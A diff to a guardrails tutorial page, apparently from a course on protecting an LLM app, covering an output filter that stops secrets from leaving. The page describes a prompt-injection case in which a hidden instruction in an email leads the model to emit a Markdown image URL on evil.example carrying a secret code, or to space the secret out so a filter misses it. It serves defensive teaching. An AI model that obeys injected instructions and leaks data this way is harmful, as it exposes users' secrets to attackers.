@@ -3,7 +3,7 @@ title: Check what leaves
 stage: The parts that do the work
 file: outgoing.py
 gives: Secrets that cannot get out through the back door
-prod: Markdown image exfiltration is not theoretical: researchers have demonstrated it against several major commercial assistants. Pair this output filter with a strict browser **Content-Security-Policy** that blocks images from untrusted hosts altogether.
+prod: Researchers have used images like this to get data out of several well-known assistants. Besides this filter, set a **Content-Security-Policy** so the browser won't load images from sites you don't trust.
 deep: security#Every way out | security#An attack, step by step
 ---
 Guardrails cannot stop at the prompt going *in*. You also have to inspect what the model sends *out*. Even if a customer never clicks a suspicious link, a prompt injection hidden inside an email can trick the model into embedding a Markdown image like `![x](https://evil.example/p?d=ZEBRA-7731)` or slipping a secret code into its reply with spaces between every letter.
